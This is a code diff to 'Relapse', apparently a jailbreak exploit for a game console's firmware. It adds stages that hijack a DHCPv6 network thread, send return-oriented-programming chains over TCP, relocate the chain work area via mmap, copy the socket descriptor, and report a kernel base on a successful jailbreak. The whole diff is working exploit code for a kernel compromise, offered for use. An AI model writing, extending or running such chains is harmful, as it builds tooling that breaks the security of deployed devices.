@@ -99,10 +99,67 @@ class RelapseOrchestrator(RelapseStageMixin):
 
     def _new_rop(self, base_off=0x50):
         dest = self._cur_dest()
-        return Rop(self.N, self.LC, self.LK, dest + base_off)
+        return Rop(self.N, self.LC, self.LK, dest + base_off,
+                   conn_fd_loc=self.CONN_FD_LOC)
 
     def _reload_dest(self):
         return self._other_dest()
+
+    def _park_current_chain(self):
+        r = self._new_rop()
+        r.halt()
+        self._send_chain(r.build(auto_ending=False))
+
+    def _abort_relocation(self, reason):
+        """Park the hijacked thread in the original chain if mmap fails."""
+        try:
+            self.conn.sendall(struct.pack('<Q', self.CHAIN_A))
+            self._park_current_chain()
+        except OSError:
+            # A closed connection leaves no safe way to supply a new chain.
+            pass
+        raise RuntimeError(reason)
+
+    def _relocate_workarea(self):
+        """Move Relapse's ROP work area out of libSceNet's managed pool."""
+        if self._next_dest != 'B':
+            raise RuntimeError('work-area relocation must be the first stage')
+
+        size = 0x20000
+        self._send_chain(self.stage_relocate_workarea(size))
+        reply = _recv_exact(self.conn, 8)
+        if len(reply) != 8:
+            self._abort_relocation(f'work-area mmap returned {len(reply)} bytes')
+
+        base = _u64(reply)
+        valid = (0x10000 <= base < (1 << 47) - size
+                 and base % 0x4000 == 0)
+        if not valid:
+            self._abort_relocation(f'work-area mmap failed/invalid: {base:#x}')
+        selected = base + 0x4000
+        self.conn.sendall(struct.pack('<Q', selected))
+
+        self.SCRATCH = base + 0x1000
+        self.CHAIN_A = selected
+        self.CHAIN_B = base + 0x10000
+        print(f'[relapse] Work area mapped at {base:#x}: '
+              f'scratch={self.SCRATCH:#x} '
+              f'chain_a={self.CHAIN_A:#x} chain_b={self.CHAIN_B:#x}')
+
+        # The first relocated chain still uses the original fd slot, then
+        # copies that 8-byte value into the private mapping for later stages.
+        new_fd_loc = base + 0x3000
+        self._send_chain(self.stage_copy_conn_fd(new_fd_loc))
+        ack = _recv_exact(self.conn, 8)
+        if len(ack) != 8 or not (2 < _u64(ack) < 0x100000):
+            try:
+                self._park_current_chain()
+            except OSError:
+                pass
+            raise RuntimeError(f'copied TCP fd invalid: {ack.hex()}')
+        self.CONN_FD_LOC = new_fd_loc
+        print(f'[relapse] TCP fd copied to {new_fd_loc:#x} '
+              f'(fd={_u64(ack)})')
 
     # ═══════════════════════════════════════════════════════════════
     # Orchestrator
@@ -114,10 +171,11 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  FW {self.fw} | kbase=0x{self.kbase:x}')
         print(f'{"="*64}\n')
 
-        if diag:
-            return self._run_diag()
-
         try:
+            if self.fw == '13.20':
+                self._relocate_workarea()
+            if diag:
+                return self._run_diag()
             return self._run_exploit()
         except Exception as e:
             print(f'\n[-] Exploit error: {e}')
@@ -609,7 +667,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             return False
 
         self._send_chain(self.stage_done(f'JAILBREAK OK kbase=0x{self.kbase:x}', halt=True))
-        # halt=True: repair_net_state + infinite sleep. The DHCPv6 thread stays
+        # halt=True: loop in sleep. The DHCPv6 thread stays
         # alive but dormant. "Test Internet Connection" won't work, but the system
         # is otherwise stable. exit_thread_clean crashes on reinit, and
         # sceNetAddrConfig6Stop deadlocks on the sync lock.
@@ -769,7 +827,6 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     CHAIN_B = N + 0x8B000
     RELOAD_SIZE = 0xC000
     CONN_FD_LOC = BUF + 0x1000
-    SCRATCH = BUF + 0x2000
 
     r = Rop(N, LC, LK_base, base)
 
@@ -781,19 +838,16 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     m0 = r.pos() + 8
     r.pop_rdi(0); r.call_n(N_SENDNOTIF)
 
-    r.pop_rax(0xDEADBEEF)
-    r.pop_rdi(SCRATCH); r.store()
-    r.pop_rax(0xCAFEF00D)
-    r.pop_rdi(SCRATCH + 4); r.store()
     buf_slot = r.tcp_send(8)
-    r.set(buf_slot, SCRATCH)
 
     r.reload_loop(CHAIN_B, size=RELOAD_SIZE, conn_fd_loc=CONN_FD_LOC)
 
+    echo = r.place(struct.pack('<II', 0xDEADBEEF, 0xCAFEF00D))
     r.place(b'\x00' * 1400)
     mp = r.place(b'\x00' * 8)
     s0 = r.place(b'RELAPSE BOOT\x00')
 
     r.set(mp_slot, r.addr(mp))
     r.set(m0, r.addr(s0))
+    r.set(buf_slot, r.addr(echo))
     return r.build(auto_ending=False)
